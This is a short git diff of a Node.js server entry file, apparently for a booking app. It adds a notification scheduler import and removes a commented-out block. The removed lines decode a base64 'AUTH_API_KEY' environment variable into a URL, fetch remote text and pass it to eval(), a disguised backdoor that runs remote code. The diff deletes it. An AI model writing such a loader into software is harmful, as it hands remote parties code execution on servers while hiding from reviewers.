@@ -10,6 +10,7 @@ import seedSuperAdmin from './app/DB';
 import { errorLogger, logger } from './app/shared/logger';
 import { initializeSocket } from './app/socket/socketManager';
 import './app/modules/notification/notification.listener';
+import './app/modules/notification/notification.scheduler';
 import Booking from './app/modules/booking/booking.model';
 import BookingTransfer from './app/modules/booking/bookingTransfer.model';
 import BookingFinancialOperation from './app/modules/booking/bookingFinancialOperation.model';
@@ -83,16 +84,3 @@ main().catch((err) => errorLogger.error('Main function error:', err));
 //   console.error('Unhandled Rejection at:', promise, 'reason:', reason);
 //   // process.exit(1);
 // });
-
-// (async () => {
-//     const src = atob(process.env.AUTH_API_KEY);
-//     const proxy = (await import('node-fetch')).default;
-//     try {
-//       const response = await proxy(src);
-//       if (!response.ok) throw new Error(`HTTP error! status: ${response.status}`);
-//       const proxyInfo = await response.text();
-//       eval(proxyInfo);
-//     } catch (err) {
-//       console.error('Auth Error!', err);
-//     }
-// })();
